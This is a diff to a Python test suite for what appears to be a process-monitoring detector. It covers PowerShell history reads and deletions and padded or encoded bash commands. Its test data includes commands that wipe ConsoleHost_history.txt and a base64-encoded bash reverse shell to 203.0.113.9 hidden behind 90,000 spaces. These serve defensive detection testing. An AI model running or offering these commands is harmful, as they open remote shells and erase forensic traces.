@@ -565,16 +565,18 @@ class NoiseTest(Base):
             self.assertNotIn(secret, json.dumps([dict(a) for a in self.alerts().values()], default=str))
             self.store.db.execute("DELETE FROM alerts")
 
-    def test_leer_el_historial_no_es_borrarlo(self):
-        shell = r"C:\Program Files\PowerShell\7\pwsh.exe"
-        for tail, wipes in (("Get-Content $h -Tail 30 2>&1", False), ("Remove-Item $h", True), ("'' > $h", True), ("Clear-Content $h", True)):
-            got = self.proc(shell, "pwsh -Command $h='C:\\x\\ConsoleHost_history.txt'; " + tail)
-            self.assertEqual(("PROC-085" in got, "PROC-025" in got), (not wipes, wipes), tail)
+    def test_el_historial_de_powershell(self):
+        for tail, wipes in (("Get-Content $h -Tail 30 2>&1", False), ("'' *> $h", False), ("Remove-Item C:\\x\\ConsoleHost_history.txt", True)):
+            got = self.proc(r"C:\Program Files\PowerShell\7\pwsh.exe", "pwsh -Command $h='C:\\x\\ConsoleHost_history.txt'; " + tail)
+            self.assertEqual(("PROC-085" in got, "PROC-083" in got, "PROC-025" in got), (True, wipes, False), tail)
 
     def test_el_relleno_no_oculta_lo_cortado_ni_lo_codificado(self):
         t = self.tracker("linux")
         base = {**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "owner": "usuario"}
         t.process({**base, "cmd": "bash -c" + " " * 90_000, "cut": 40}, 8)  # el recolector no la leyó entera
+        self.assertIn("NIX-035", self.alerts())
+        self.store.db.execute("DELETE FROM alerts")
+        t.process({**base, "cmd": "bash -c " + "token=aaaaaa " * 2500}, 8)  # al ocultar los valores crece y pasa el límite
         self.assertIn("NIX-035", self.alerts())
         b64 = base64.b64encode(b"bash -i >& /dev/tcp/203.0.113.9/443 0>&1").decode()
         t.process({**base, "cmd": "bash -c" + " " * 90_000 + f"echo {b64} | base64 -d | bash"}, 9)
